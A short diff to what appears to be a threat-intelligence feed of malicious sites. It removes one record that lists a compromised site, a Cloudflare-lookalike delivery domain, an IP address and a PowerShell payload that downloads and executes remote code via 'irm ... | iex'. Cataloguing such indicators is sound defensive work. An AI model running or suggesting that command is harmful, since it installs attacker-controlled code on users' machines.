@@ -982,24 +982,5 @@
     ],
     "ReportId": "cmxhj2gf801d20omlrnrnekb2",
     "ScannedAt": "2026-12-10T12:22:59.206000+00:00"
-  },
-  {
-    "UrlDomain": "www.krishnahaveli.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/351ad3c0234cb0f2"
-    ],
-    "IP": [
-      "185.129.138.90"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/351ad3c0234cb0f2'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/351ad3c0234cb0f2"
-    ],
-    "ReportId": "cmxhgdjo901b80oml9tcgwh64",
-    "ScannedAt": "2026-12-10T11:07:37.893000+00:00"
   }
 ]
